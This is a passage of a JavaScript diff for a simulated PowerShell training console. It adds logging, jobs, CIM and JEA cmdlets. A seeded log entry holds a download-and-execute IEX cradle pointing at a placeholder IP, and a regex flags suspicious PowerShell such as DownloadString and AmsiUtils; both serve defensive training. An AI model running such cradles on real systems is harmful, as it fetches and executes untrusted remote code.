+  var _addTypeX3 = COMMANDS['add-type'] && COMMANDS['add-type'].impl;
+  def('Add-Type', 'Adds a .NET class from C# code or loads an assembly, so PowerShell can use it.', function (b, input, ctx) {
+    if (this.langMode() === 'ConstrainedLanguage') throw new PSError('Add-Type : Cannot add type. Definition of new types is not supported in this language mode.');
+    if (b.has('AssemblyName')) { var an = toStr(b.get('AssemblyName')); if (/windows\.forms|presentationframework|system\.drawing/i.test(an)) { this._assemblies = (this._assemblies || []).concat([an]); return []; } }
+    if (_addTypeX3) return _addTypeX3.call(this, b, input, ctx);
+    throw new PSError('Add-Type works in real PowerShell, but compiling C# isn\'t possible in this practice console. Try it on your lab machine.', 'unsupported');
+  });
+
+  // ---- PowerShell's own logging: script block logging to the Operational log ----
+  var X3_SBL = 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging';
+  Session.prototype.sblOn = function () {
+    var k = this.regGet(X3_SBL);
+    if (!k || !k.values) return false;
+    var v = k.values.filter(function (x) { return toStr(x[0]).toLowerCase() === 'enablescriptblocklogging'; })[0];
+    return !!v && Number(v[1]) === 1;
+  };
+  function x3Guid(n) { var h = ('00000000' + (n * 2654435761 >>> 0).toString(16)).slice(-8); return h + '-5c1e-4b7a-9d2f-' + ('000000000000' + (n * 40503 >>> 0).toString(16)).slice(-12); }
+  var X3_SUSPICIOUS = /invoke-expression|\biex\b|downloadstring|frombase64string|-encodedcommand|net\.webclient|amsiutils|virtualalloc/i;
+  var _runX3 = Session.prototype.run;
+  Session.prototype.run = function (code) {
+    var text = String(code || '');
+    if (text.trim() && !this._inJob) {
+      var on = false; try { on = this.sblOn(); } catch (e) { on = false; }
+      if (on || X3_SUSPICIOUS.test(text)) {
+        this._psOp = this._psOp || [];
+        this._psOp.push({ time: new Date(), level: on && !X3_SUSPICIOUS.test(text) ? 'Verbose' : 'Warning', id: 4104, msg: 'Creating Scriptblock text (1 of 1):\r\n' + text.replace(/\s+$/, '') + '\r\n\r\nScriptBlock ID: ' + x3Guid(this._psOp.length + 7) + '\r\nPath: ', user: 'LAB\\' + this.user });
+      }
+    }
+    return _runX3.call(this, code);
+  };
+  function x3OpSeed() {
+    var t = function (m) { return new Date(Date.now() - m * 60000); };
+    return [
+      { time: t(2 * 1440 + 312), level: 'Warning', id: 4104, user: 'LAB\\svc-deploy', msg: 'Creating Scriptblock text (1 of 1):\r\nIEX (New-Object Net.WebClient).DownloadString(\'http://198.51.100.23/update.ps1\')\r\n\r\nScriptBlock ID: 3f1d2a77-5c1e-4b7a-9d2f-0000000a11ce\r\nPath: ' },
+      { time: t(2 * 1440 + 313), level: 'Information', id: 40962, user: 'LAB\\svc-deploy', msg: 'PowerShell console is ready for user input' },
+      { time: t(2 * 1440 + 314), level: 'Information', id: 40961, user: 'LAB\\svc-deploy', msg: 'PowerShell console is starting up' }
+    ];
+  }
+  var _winEvX3 = COMMANDS['get-winevent'].impl;
+  COMMANDS['get-winevent'].impl = function (b, input, ctx) {
+    var fh = b.get('FilterHashtable'), logs, self = this;
+    if (b.has('ListLog')) { var r0 = _winEvX3.call(this, b, input, ctx); return toArr(r0).concat([{ __type: 'PSCustomObject', LogMode: 'Circular', MaximumSizeInBytes: 15728640, RecordCount: 2031, LogName: 'Microsoft-Windows-PowerShell/Operational' }]); }
+    if (fh && fh.__hash) logs = toArr(fh.__data.logname || []).map(toStr); else logs = toArr(b.get('LogName', 0) || []).map(toStr);
+    if (!logs.some(function (l) { return /^microsoft-windows-powershell\/operational$/i.test(l); })) return _winEvX3.call(this, b, input, ctx);
+    var ev = x3OpSeed().concat(this._psOp || []);
+    if (fh && fh.__hash) {
+      if (fh.__data.id !== undefined) { var ids = toArr(fh.__data.id).map(Number); ev = ev.filter(function (e) { return ids.indexOf(e.id) >= 0; }); }
+      if (fh.__data.level !== undefined) { var lv = toArr(fh.__data.level).map(Number), map = { Critical: 1, Error: 2, Warning: 3, Information: 4, Verbose: 5 }; ev = ev.filter(function (e) { return lv.indexOf(map[e.level]) >= 0; }); }
+      if (fh.__data.starttime !== undefined) ev = ev.filter(function (e) { return e.time >= fh.__data.starttime; });
+    }
+    ev.sort(function (a, c) { return c.time - a.time; });
+    var out = ev.map(function (e, i) { return { __type: 'EventRecord', TimeCreated: e.time, Id: e.id, LevelDisplayName: e.level, Level: ({ Warning: 3, Information: 4, Verbose: 5 })[e.level], ProviderName: 'Microsoft-Windows-PowerShell', Message: e.msg, LogName: 'Microsoft-Windows-PowerShell/Operational', MachineName: curHost(self).toLowerCase() + '.lab.local', UserId: e.user, RecordId: 2031 - i }; });
+    if (b.has('MaxEvents')) out = out.slice(0, Number(b.get('MaxEvents')));
+    if (!out.length) { this.nonTerm('Get-WinEvent : No events were found that match the specified selection criteria.', ctxFor(b)); return []; }
+    return out;
+  };
+
+  // ---- secrets: a plain string secret comes back as itself ----
+  var _getSecretX3 = COMMANDS['get-secret'].impl;
+  COMMANDS['get-secret'].impl = function (b, input, ctx) {
+    var n = toStr(b.get('Name', 0)), s = this.vault()[n.toLowerCase()];
+    if (s && s.Type === 'String') return s.value;
+    return _getSecretX3.call(this, b, input, ctx);
+  };
+
+  // ---- Select-String -AllMatches and -Context ----
+  var _selStrX3 = COMMANDS['select-string'].impl;
+  COMMANDS['select-string'].impl = function (b, input, ctx) {
+    var res = _selStrX3.call(this, b, input, ctx), self = this;
+    if (!b.has('AllMatches') && !b.has('Context')) return res;
+    var pat = toArr(b.get('Pattern', 0)).map(toStr).join('|'), flags = b.sw('CaseSensitive') ? 'g' : 'gi';
+    var ctxv = b.has('Context') ? toArr(b.get('Context')).map(Number) : null, pre = ctxv ? ctxv[0] : 0, post = ctxv ? (ctxv.length > 1 ? ctxv[1] : ctxv[0]) : 0;
+    toArr(res).forEach(function (r) {
+      if (!r || r.__type !== 'MatchInfo') return;
+      if (b.sw('AllMatches')) { var g = new RegExp(pat, flags), m, all = []; while ((m = g.exec(r.Line))) { all.push({ __type: 'PSCustomObject', Value: m[0], Index: m.index, Length: m[0].length, Groups: m.map(function (x, gi) { return { __type: 'PSCustomObject', Value: x === undefined ? '' : x, Name: String(gi) }; }) }); if (m[0] === '') g.lastIndex++; } r.Matches = all; }
+      if (ctxv && r.Path) {
+        var nd = self.node(r.Path), lines = nd ? (nd.content || '').replace(/\r\n/g, '\n').split('\n') : [], i = r.LineNumber - 1;
+        var before = lines.slice(Math.max(0, i - pre), i), after = lines.slice(i + 1, i + 1 + post);
+        r.Context = { __type: 'PSCustomObject', PreContext: before, PostContext: after };
+        r.__line = before.map(function (l, bi) { return '  ' + r.Filename + ':' + (r.LineNumber - before.length + bi) + ':' + l; }).concat(['> ' + r.Filename + ':' + r.LineNumber + ':' + r.Line]).concat(after.map(function (l, ai) { return '  ' + r.Filename + ':' + (r.LineNumber + 1 + ai) + ':' + l; })).join('\n');
+      }
+    });
+    return res;
+  };
+
+  // ---- jobs: run at once, collect later ----
+  Session.prototype.jobs = function () { return this._jobs || (this._jobs = []); };
+  function x3RunJob(session, sb, argList, name) {
+    var job = { __type: 'PSRemotingJob', Id: (session._jobId = (session._jobId || 0) + 2) - 1, Name: name || 'Job' + session._jobId / 2, PSJobTypeName: 'BackgroundJob', State: 'Running', HasMoreData: true, Location: 'localhost', Command: (sb && sb.__src && sb.body) ? '(script block)' : '' };
+    var saved = session.out; session.out = []; session._inJob = true;
+    try {
+      var body = sb.body || [], params = [], lead = 0;
+      if (body[0] && body[0].t === 'param') { params = body[0].params; lead = 1; }
+      var args = toArr(argList).map(function (v) { return { name: null, value: { t: 'lit', v: v } }; });
+      job.__out = toArr(session.invokeFunction({ t: 'funcdef', name: 'Job', attrs: [], params: params, body: body.slice(lead), blocks: null }, { name: 'Job', args: args }, null));
+      job.__errs = session.out.filter(function (l) { return l.cls === 'err'; }).map(function (l) { return l.text; });
+      job.State = 'Completed';
+    } catch (ex) { job.__out = []; job.__errs = [ex.message]; job.State = 'Failed'; }
+    finally { session.out = saved; session._inJob = false; }
+    session.jobs().push(job);
+    return job;
+  }
+  DEFAULT_PROPS.PSRemotingJob = ['Id', 'Name', 'PSJobTypeName', 'State', 'HasMoreData', 'Location', 'Command'];
+  def('Start-Job', 'Runs a script block in the background as a job. Get the results later with Receive-Job.', function (b) {
+    var sb = b.get('ScriptBlock', 0);
+    if (!sb || sb.__type !== 'ScriptBlock') throw new PSError('Start-Job needs -ScriptBlock { ... }.');
+    return x3RunJob(this, sb, b.get('ArgumentList'), b.has('Name') ? toStr(b.get('Name')) : null);
+  });
+  function x3Jobs(session, b, input) {
+    var list = session.jobs();
+    if (input && input.length) return input.filter(function (j) { return j && j.__type === 'PSRemotingJob'; });
+    if (b.has('Id')) { var ids = toArr(b.get('Id')).map(Number); return list.filter(function (j) { return ids.indexOf(j.Id) >= 0; }); }
+    var n = b.get('Name', 0); if (n !== undefined && toArr(n).every(function (x) { return x && x.__type === 'PSRemotingJob'; })) return toArr(n);
+    if (n !== undefined) { var rs = toArr(n).map(wildToRe); return list.filter(function (j) { return rs.some(function (r) { return r.test(j.Name); }); }); }
+    var jb = b.get('Job'); if (jb !== undefined) return toArr(jb);
+    return list;
+  }
+  def('Get-Job', 'Lists your background jobs and their state.', function (b, input) { return x3Jobs(this, b, input); });
+  def('Wait-Job', 'Waits until jobs finish, then passes them on.', function (b, input) { return x3Jobs(this, b, input); });
+  def('Receive-Job', 'Gets the output of background jobs. Add -Keep to be able to read it again.', function (b, input) {
+    var self = this, out = [];
+    x3Jobs(this, b, input).forEach(function (j) {
+      if (!j.HasMoreData) return;
+      out = out.concat(j.__out || []);
+      (j.__errs || []).forEach(function (e) { self.nonTerm(e, ctxFor(b)); });
+      if (!b.sw('Keep')) j.HasMoreData = false;
+    });
+    if (b.sw('AutoRemoveJob')) { var gone = x3Jobs(this, b, input); this._jobs = this.jobs().filter(function (j) { return gone.indexOf(j) < 0; }); }
+    return out;
+  });
+  def('Remove-Job', 'Removes finished background jobs from the list.', function (b, input) { var gone = x3Jobs(this, b, input); this._jobs = this.jobs().filter(function (j) { return gone.indexOf(j) < 0; }); return []; });
+
+  // ---- CIM sessions, more classes, WQL and methods ----
+  Session.prototype.cimSessions = function () { return this._cims || (this._cims = []); };
+  DEFAULT_PROPS.CimSession = ['Id', 'Name', 'InstanceId', 'ComputerName', 'Protocol'];
+  def('New-CimSession', 'Opens a reusable management connection to one or more computers (WSMan, or DCOM for old machines).', function (b) {
+    var self = this, proto = b.has('SessionOption') ? 'DCOM' : 'WSMAN', out = [];
+    toArr(b.get('ComputerName', 0) || COMPUTER).forEach(function (n) {
+      var nm = toStr(n);
+      if (!labHost(nm)) { self.nonTerm('New-CimSession : WinRM cannot complete the operation. Verify that the specified computer name is valid, that the computer is accessible over the network, and that a firewall exception for the WinRM service is enabled. (' + nm + ')', ctxFor(b)); return; }
+      var id = self.cimSessions().length + 1;
+      var s = { __type: 'CimSession', Id: id, Name: 'CimSession' + id, InstanceId: x3Guid(id + 40), ComputerName: nm.toUpperCase(), Protocol: proto };
+      self.cimSessions().push(s); out.push(s);
+    });
+    return out;
+  });
+  def('New-CimSessionOption', 'Settings for a CIM session, such as -Protocol Dcom for computers without WinRM.', function (b) { return { __type: 'CimSessionOptions', Protocol: toStr(b.get('Protocol') || 'Wsman') }; });
+  def('Get-CimSession', 'Lists your open CIM sessions.', function (b) { var n = b.get('ComputerName'); var l = this.cimSessions(); if (n !== undefined) { var rs = toArr(n).map(wildToRe); l = l.filter(function (s) { return rs.some(function (r) { return r.test(s.ComputerName); }); }); } return l; });
+  def('Remove-CimSession', 'Closes CIM sessions.', function (b, input) { var gone = input && input.length ? input : toArr(b.get('CimSession', 0) || []); this._cims = this.cimSessions().filter(function (s) { return gone.indexOf(s) < 0; }); return []; });
+  var X3_CLASSES = ['Win32_OperatingSystem', 'Win32_ComputerSystem', 'Win32_BIOS', 'Win32_LogicalDisk', 'Win32_DiskDrive', 'Win32_Volume', 'Win32_Service', 'Win32_Process', 'Win32_Processor', 'Win32_PhysicalMemory', 'Win32_NetworkAdapterConfiguration', 'Win32_QuickFixEngineering', 'Win32_Share'];
+  def('Get-CimClass', 'Finds CIM classes by name, with their properties and methods.', function (b) {
+    var n = b.get('ClassName', 0), re = n === undefined ? /^win32_/i : wildToRe(n);
+    return X3_CLASSES.filter(function (c) { return re.test(c); }).map(function (c) { return { __type: 'CimClass', CimClassName: c, CimClassMethods: (X3_METHODS[c] || []).map(function (m) { return { __type: 'CimMethod', Name: m[0], ReturnType: 'UInt32', Parameters: m[1], toString: function () { return m[0]; } }; }), CimClassProperties: '{Caption, Description, Name...}' }; });
+  });
+  var X3_STARTNAME = { labagent: 'LAB\\svc-deploy', labreport: 'LAB\\svc-report', mssqlserver: 'NT Service\\MSSQLSERVER', sqlserveragent: 'NT Service\\SQLSERVERAGENT', winrm: 'NT AUTHORITY\\NetworkService', dnscache: 'NT AUTHORITY\\NetworkService', w32time: 'NT AUTHORITY\\LocalService', spooler: 'LocalSystem' };
+  var X3_METHODS = {
+    Win32_Service: [['StartService', '{}'], ['StopService', '{}'], ['PauseService', '{}'], ['ResumeService', '{}'], ['ChangeStartMode', '{StartMode}'], ['Change', '{DisplayName, PathName, ServiceType...}'], ['Delete', '{}']],
+    Win32_Process: [['Create', '{CommandLine, CurrentDirectory, ProcessStartupInformation}'], ['Terminate', '{Reason}'], ['GetOwner', '{}']],
+    Win32_OperatingSystem: [['Reboot', '{}'], ['Shutdown', '{}'], ['Win32Shutdown', '{Flags, Reserved}']]
+  };
+  DEFAULT_PROPS.CimClass = ['CimClassName', 'CimClassMethods', 'CimClassProperties'];
+  DEFAULT_PROPS.CimMethod = ['Name', 'ReturnType', 'Parameters'];
+  function x3Svc(session, h) {
+    var fake = { get: function () { return undefined; }, has: function () { return false; }, sw: function () { return false; }, pos: [], raw: [], named: {} };
+    return toArr(withHost(session, h, function () { return COMMANDS['get-service'].impl.call(session, fake, null, {}); }));
+  }
+  function x3Where(objs, cond) {
+    if (!cond) return objs;
+    var parts = cond.split(/\s+and\s+/i);
+    return objs.filter(function (o) {
+      return parts.every(function (p) {
+        var m = /^\s*(\w+)\s*(=|<>|!=|>=|<=|>|<|like)\s*'?([^']*?)'?\s*$/i.exec(p); if (!m) return true;
+        var v = o[Object.keys(o).filter(function (k) { return k.toLowerCase() === m[1].toLowerCase(); })[0]], w = m[3];
+        var vs = toStr(v).toLowerCase(), ws = w.toLowerCase(), num = !isNaN(Number(w)) && w !== '';
+        switch (m[2].toLowerCase()) {
+          case '=': return num ? Number(v) === Number(w) : vs === ws;
+          case '<>': case '!=': return num ? Number(v) !== Number(w) : vs !== ws;
+          case '>': return Number(v) > Number(w); case '<': return Number(v) < Number(w);
+          case '>=': return Number(v) >= Number(w); case '<=': return Number(v) <= Number(w);
+          case 'like': return new RegExp('^' + ws.replace(/[.+^${}()|\\]/g, '\\$&').replace(/%/g, '.*').replace(/_/g, '.') + '$', 'i').test(vs);
+        }
+        return true;
+      });
+    });
+  }
+  var _cimX3 = COMMANDS['get-ciminstance'].impl;
+  COMMANDS['get-ciminstance'].impl = function (b, input, ctx) {
+    var self = this, query = b.has('Query') ? toStr(b.get('Query')) : null, cls = toStr(b.get('ClassName', 0) || b.get('Class') || ''), filter = b.has('Filter') ? toStr(b.get('Filter')) : null;
+    if (query) {
+      var qm = /^\s*select\s+(.+?)\s+from\s+(\w+)(?:\s+where\s+(.+))?\s*$/i.exec(query);
+      if (!qm) throw new PSError('Get-CimInstance : Invalid query. Use WQL like: SELECT Name, State FROM Win32_Service WHERE State = \'Stopped\'');
+      cls = qm[2]; filter = qm[3] || null;
+    }
+    var hosts = null;
+    if (b.has('CimSession')) hosts = toArr(b.get('CimSession')).map(function (s) { return s && s.__type === 'CimSession' ? s.ComputerName : toStr(s); });
+    var lc = cls.toLowerCase();
+    var custom = ['win32_service', 'win32_processor', 'win32_physicalmemory', 'win32_quickfixengineering'].indexOf(lc) >= 0;
+    if (!hosts && !custom && !query) return _cimX3.call(this, b, input, ctx);
+    var one = function (h) {
+      if (lc === 'win32_service') return x3Svc(self, h).map(function (s) { return { __type: 'CimService', Name: s.Name, DisplayName: s.DisplayName, State: toStr(s.Status), StartMode: { Automatic: 'Auto', Manual: 'Manual', Disabled: 'Disabled' }[toStr(s.StartType)] || toStr(s.StartType), ProcessId: toStr(s.Status) === 'Running' ? 1000 + s.Name.length * 37 : 0, StartName: X3_STARTNAME[s.Name.toLowerCase()] || 'LocalSystem', SystemName: h, PSComputerName: hosts ? h : undefined }; });
+      if (lc === 'win32_processor') return [{ __type: 'PSCustomObject', DeviceID: 'CPU0', Name: 'Intel(R) Xeon(R) Gold 6338 CPU @ 2.00GHz', NumberOfCores: h === 'LAB-SQL01' ? 8 : 4, NumberOfLogicalProcessors: h === 'LAB-SQL01' ? 8 : 4, LoadPercentage: h === 'LAB-WEB02' ? 7 : 12, SystemName: h }];
+      if (lc === 'win32_physicalmemory') return [{ __type: 'PSCustomObject', BankLabel: 'None', Capacity: h === 'LAB-SQL01' ? 34359738368 : 8589934592, DeviceLocator: 'M0001', Manufacturer: 'Microsoft Corporation', PSComputerName: h }];
+      if (lc === 'win32_quickfixengineering') return [['KB5048654', 12], ['KB5044281', 40], ['KB5043050', 70]].map(function (k) { return { __type: 'PSCustomObject', HotFixID: k[0], Description: 'Security Update', InstalledOn: daysAgo(k[1]), CSName: h }; });
+      var bb = Object.create(b); bb.get = function (n, p) { if (/^classname$/i.test(n) || p === 0) return cls; if (/^filter$/i.test(n)) return filter || undefined; if (/^(cimsession|query|computername)$/i.test(n)) return undefined; return b.get(n, p); };
+      bb.has = function (n) { if (/^(cimsession|query|computername)$/i.test(n)) return false; if (/^filter$/i.test(n)) return !!filter; return b.has(n); };
+      return toArr(withHost(self, h, function () { return COMMANDS['get-ciminstance'].impl.call(self, bb, input, ctx); }));
+    };
+    var targets = hosts || (b.has('ComputerName') ? toArr(b.get('ComputerName')).map(toStr) : [curHost(this)]), out = [];
+    targets.forEach(function (h) { var nm = toStr(h).split('.')[0].toUpperCase(); if (!labHost(nm)) { self.nonTerm('Get-CimInstance : WinRM cannot complete the operation. (' + h + ' could not be reached.)', ctxFor(b)); return; } out = out.concat(withHost(self, nm, function () { return one(nm); }).map(function (o) { if (hosts && o && typeof o === 'object' && o.PSComputerName === undefined) o.PSComputerName = nm; return o; })); });
+    if (filter && custom) out = x3Where(out, filter.replace(/"/g, "'"));
+    if (query) { var props = /^\s*select\s+(.+?)\s+from/i.exec(query)[1]; if (props.trim() !== '*') { var pl = props.split(',').map(function (p) { return p.trim(); }); out = out.map(function (o) { var r = { __type: 'PSCustomObject' }; pl.forEach(function (p) { var k = Object.keys(o).filter(function (kk) { return kk.toLowerCase() === p.toLowerCase(); })[0]; r[k || p] = k ? o[k] : null; }); if (o.PSComputerName) r.PSComputerName = o.PSComputerName; return r; }); } }
+    return out;
+  };
+  DEFAULT_PROPS.CimService = ['Name', 'State', 'StartMode', 'SystemName'];
+  def('Invoke-CimMethod', 'Runs a method of a CIM class or object, such as StopService on a Win32_Service instance.', function (b, input) {
+    var self = this, m = toStr(b.get('MethodName', 1) || ''), objs = input && input.length ? input : toArr(b.get('InputObject') || []);
+    if (!m) throw new PSError('Invoke-CimMethod needs -MethodName, like: -MethodName StopService');
+    if (!objs.length) { if (/^win32_process$/i.test(toStr(b.get('ClassName', 0))) && /^create$/i.test(m)) return { __type: 'PSCustomObject', ProcessId: 4812, ReturnValue: 0, PSComputerName: curHost(this) }; throw new PSError('Invoke-CimMethod : pipe a CIM instance in, or use -InputObject, for -MethodName ' + m + '.'); }
+    return objs.map(function (o) {
+      if (o && o.__type === 'CimService' && /^(startservice|stopservice)$/i.test(m)) {
+        var verb = /^start/i.test(m) ? 'start-service' : 'stop-service';
+        var fb = { get: function (n, p) { return /^name$/i.test(n) || p === 0 ? o.Name : undefined; }, has: function (n) { return /^name$/i.test(n); }, sw: function () { return false; }, pos: [], raw: [], named: {} };
+        try { withHost(self, o.SystemName, function () { COMMANDS[verb].impl.call(self, fb, null, {}); }); return { __type: 'PSCustomObject', ReturnValue: 0, PSComputerName: o.SystemName }; }
+        catch (e) { return { __type: 'PSCustomObject', ReturnValue: 2, PSComputerName: o.SystemName }; }
+      }
+      return { __type: 'PSCustomObject', ReturnValue: 0, PSComputerName: o && o.SystemName };
+    });
+  });
+
+
+  var _evalExprX3 = Session.prototype.evalExpr;
+  Session.prototype.evalExpr = function (e) {
+    if (e && e.t === 'scall' && this.langMode() === 'ConstrainedLanguage') {
+      var tn = String(e.type).toLowerCase().replace(/\s+/g, '').replace(/^system\./, '');
+      if (X3_CLM_OK.indexOf(tn) < 0 && !/^collections\.generic\./.test(tn)) throw new PSError('Cannot invoke method. Method invocation is supported only on core types in this language mode.');
+    }
+    if (e && e.t === 'index') {
+      var o = _evalExprX3.call(this, e.o);
+      if (o && o.__type === 'GroupCollection') {
+        var k = this.evalExpr(e.i), g = typeof k === 'number' ? o.__groups.filter(function (x) { return x.Name === String(k); })[0] : o.__groups.filter(function (x) { return x.Name.toLowerCase() === toStr(k).toLowerCase(); })[0];
+        return g || null;
+      }
+    }
+    return _evalExprX3.call(this, e);
+  };
+
+
+  var _castX3 = Session.prototype.cast;
+  Session.prototype.cast = function (type, v) {
+    if (/^(system\.)?void$/i.test(String(type))) return [];
+    return _castX3.call(this, type, v);
+  };
+
+
+  // ---- Just Enough Administration ----
+  function x3Psd(v, ind) {
+    ind = ind || '';
+    if (v && v.__hash) return '@{ ' + Object.keys(v.__data).map(function (k) { var kk = v.__keys[k]; return (/^[A-Za-z_]\w*$/.test(kk) ? kk : "'" + kk.replace(/'/g, "''") + "'") + ' = ' + x3Psd(v.__data[k], ind); }).join('; ') + ' }';
+    if (isArr(v)) return v.map(function (x) { return x3Psd(x, ind); }).join(', ');
+    if (typeof v === 'boolean') return v ? '$true' : '$false';
+    if (typeof v === 'number') return String(v);
+    return "'" + toStr(v).replace(/'/g, "''") + "'";
+  }
+  def('New-PSRoleCapabilityFile', 'Creates a JEA role capability file (.psrc): which commands a role may run, and with which parameter values.', function (b) {
+    var p = toStr(b.get('Path', 0)); if (!p) throw new PSError('New-PSRoleCapabilityFile needs -Path, ending in .psrc.');
+    if (!/\.psrc$/i.test(p)) throw new PSError("New-PSRoleCapabilityFile : The path '" + p + "' must end in .psrc.");
+    var lines = ['@{', '', "GUID = '" + x3Guid(p.length + 91) + "'", "Author = '" + (b.has('Author') ? toStr(b.get('Author')) : 'Test') + "'", "Description = '" + (b.has('Description') ? toStr(b.get('Description')).replace(/'/g, "''") : '') + "'", ''];
+    ['VisibleCmdlets', 'VisibleFunctions', 'VisibleExternalCommands', 'ModulesToImport'].forEach(function (k) {
+      if (!b.has(k)) { lines.push('# ' + k + ' = '); return; }
+      var items = toArr(b.get(k));
+      lines.push(k + ' = ' + items.map(function (x) { return x3Psd(x); }).join(',\r\n    '));
+    });
+    lines.push('', '}');
+    this.writeFile(p, lines.join('\r\n') + '\r\n');
+    return [];
+  });
+  def('New-PSSessionConfigurationFile', 'Creates a JEA session configuration file (.pssc): who connects, which roles they get, and as which account it runs.', function (b) {
+    var p = toStr(b.get('Path', 0)); if (!p) throw new PSError('New-PSSessionConfigurationFile needs -Path, ending in .pssc.');
+    var lines = ['@{', '', 'SchemaVersion = \'2.0.0.0\'', "GUID = '" + x3Guid(p.length + 17) + "'", "SessionType = '" + (b.has('SessionType') ? toStr(b.get('SessionType')) : 'Default') + "'"];
+    if (b.sw('RunAsVirtualAccount')) lines.push('RunAsVirtualAccount = $true');
+    if (b.has('TranscriptDirectory')) lines.push("TranscriptDirectory = '" + toStr(b.get('TranscriptDirectory')) + "'");
+    if (b.has('RoleDefinitions')) lines.push('RoleDefinitions = ' + x3Psd(b.get('RoleDefinitions')));
+    lines.push('', '}');
+    this.writeFile(p, lines.join('\r\n') + '\r\n');
+    return [];
+  });
+  def('Test-PSSessionConfigurationFile', 'Checks that a session configuration file (.pssc) is valid.', function (b) {
+    var n = this.node(toStr(b.get('Path', 0)));
+    if (!n) throw new PSError("Test-PSSessionConfigurationFile : Cannot find path '" + toStr(b.get('Path', 0)) + "' because it does not exist.");
+    if (!/SessionType\s*=/.test(n.content)) { this.emitText('WARNING: The file does not have a SessionType.', 'warn'); return false; }
+    return true;
+  });
+  Session.prototype.jeaConfigs = function () { return this._jeaConf || (this._jeaConf = {}); };
+  function x3FindPsrc(session, role) {
+    var hit = null;
+    Object.keys(session.fs).forEach(function (k) { var n = session.fs[k]; if (n.type === 'file' && /\\roleCapabilities\\[^\\]+\.psrc$/i.test(n.path) && /\\modules\\/i.test(n.path) && session.leafOf(n.path).toLowerCase() === role.toLowerCase() + '.psrc' && n.path.indexOf('\\\\') !== 0) hit = n; });
+    return hit;
+  }
+  function x3ParsePsrc(text) {
+    var out = { cmds: {}, external: [] }, sect = function (k) { var m = new RegExp('^' + k + '\\s*=\\s*([\\s\\S]*?)(?=^\\S|\\n\\}\\s*$)', 'mi').exec(text); return m ? m[1] : ''; };
+    ['VisibleCmdlets', 'VisibleFunctions'].forEach(function (k) {
+      var s = sect(k), re = /@\{((?:[^{}]|@\{[^{}]*\})*)\}/g, hm;
+      while ((hm = re.exec(s))) {
+        var inner = /@\{([^{}]*)\}/.exec(hm[1]), outer = hm[1].replace(/@\{[^{}]*\}/, '');
+        var nm = /Name\s*=\s*'([^']+)'/i.exec(outer); if (!nm) continue;
+        var pn = inner ? /Name\s*=\s*'([^']+)'/i.exec(inner[1]) : null, vs = inner ? /ValidateSet\s*=\s*((?:'[^']*'\s*,?\s*)+)/i.exec(inner[1]) : null;
+        out.cmds[nm[1].toLowerCase()] = { name: nm[1], param: pn ? pn[1] : null, set: vs ? vs[1].match(/'([^']*)'/g).map(function (x) { return x.slice(1, -1); }) : null };
+      }
+      s.replace(re, '').replace(/'([A-Za-z]+-[A-Za-z0-9*]+)'/g, function (_, n) { if (!out.cmds[n.toLowerCase()]) out.cmds[n.toLowerCase()] = { name: n, param: null, set: null }; return _; });
+    });
+    sect('VisibleExternalCommands').replace(/'([^']+)'/g, function (_, n) { out.external.push(n); return _; });
+    return out;
+  }
+  def('Register-PSSessionConfiguration', 'Registers a session configuration (a JEA endpoint) so people can connect to it by name.', function (b) {
+    var name = toStr(b.get('Name', 0)), p = toStr(b.get('Path') || ''), self = this;
+    if (!name || !p) throw new PSError('Register-PSSessionConfiguration needs -Name and -Path (the .pssc file).');
+    var n = this.node(p); if (!n) throw new PSError("Register-PSSessionConfiguration : Cannot find path '" + p + "' because it does not exist.");
+    if (this.jeaConfigs()[name.toLowerCase()] && !b.sw('Force')) throw new PSError("Register-PSSessionConfiguration : Cannot register the endpoint '" + name + "': it already exists. Use Unregister-PSSessionConfiguration first, or -Force.");
+    var roles = [], rm = /RoleDefinitions\s*=\s*(@\{[\s\S]*\})\s*$/m.exec(n.content), cmds = {}, external = [];
+    if (rm) { var gre = /'([^']+)'\s*=\s*@\{\s*RoleCapabilities\s*=\s*((?:'[^']*'\s*,?\s*)+)\}/gi, g; while ((g = gre.exec(rm[1]))) roles.push({ group: g[1], caps: g[2].match(/'([^']*)'/g).map(function (x) { return x.slice(1, -1); }) }); }
+    if (!roles.length) throw new PSError('Register-PSSessionConfiguration : The session configuration file has no RoleDefinitions, so nobody would be allowed to connect.');
+    roles.forEach(function (r) { r.caps.forEach(function (c) {
+      var f = x3FindPsrc(self, c);
+      if (!f) throw new PSError("Register-PSSessionConfiguration : The role capability '" + c + "' wasn't found. Put " + c + ".psrc in a RoleCapabilities folder inside a module folder, like C:\\Program Files\\WindowsPowerShell\\Modules\\LabTools\\RoleCapabilities\\" + c + '.psrc');
+      var parsed = x3ParsePsrc(f.content); Object.keys(parsed.cmds).forEach(function (k) { cmds[k] = parsed.cmds[k]; }); external = external.concat(parsed.external);
+    }); });
+    if (b.sw('WhatIf')) { this.emitText('What if: Performing the operation "Register-PSSessionConfiguration" on target "Name: ' + name + '".'); return []; }
+    this.jeaConfigs()[name.toLowerCase()] = { name: name, roles: roles, cmds: cmds, external: external, virtual: /RunAsVirtualAccount\s*=\s*\$true/i.test(n.content), host: curHost(this) };
+    this.emitText('WARNING: Register-PSSessionConfiguration may need to restart the WinRM service if a configuration using this name has recently been unregistered, certain system data structures may still be cached. In that case, a restart of WinRM may be required.', 'warn');
+    return [];
+  });
+  def('Unregister-PSSessionConfiguration', 'Removes a registered session configuration (endpoint).', function (b) {
+    var name = toStr(b.get('Name', 0)); if (!this.jeaConfigs()[name.toLowerCase()]) throw new PSError("Unregister-PSSessionConfiguration : No session configuration matches criteria \"" + name + '".');
+    delete this.jeaConfigs()[name.toLowerCase()]; return [];
+  });
+  DEFAULT_PROPS.PSSessionConfig = ['Name', 'PSVersion', 'StartupScript', 'RunAsUser', 'Permission'];
+  def('Get-PSSessionConfiguration', 'Lists the session configurations (endpoints) on this computer.', function (b) {
+    var base = [['microsoft.powershell', 'NT AUTHORITY\\INTERACTIVE AccessAllowed, BUILTIN\\Administrators AccessAllowed, BUILTIN\\Remote Management Users AccessAllowed'], ['microsoft.powershell.workflow', 'BUILTIN\\Administrators AccessAllowed, BUILTIN\\Remote Management Users AccessAllowed'], ['microsoft.powershell32', 'NT AUTHORITY\\INTERACTIVE AccessAllowed, BUILTIN\\Administrators AccessAllowed, BUILTIN\\Remote Management Users AccessAllowed'], ['microsoft.windows.servermanagerworkflows', 'NT AUTHORITY\\INTERACTIVE AccessAllowed, BUILTIN\\Administrators AccessAllowed']];
+    var self = this, out = base.map(function (x) { return { __type: 'PSSessionConfig', Name: x[0], PSVersion: '5.1', StartupScript: '', RunAsUser: '', Permission: x[1] }; });
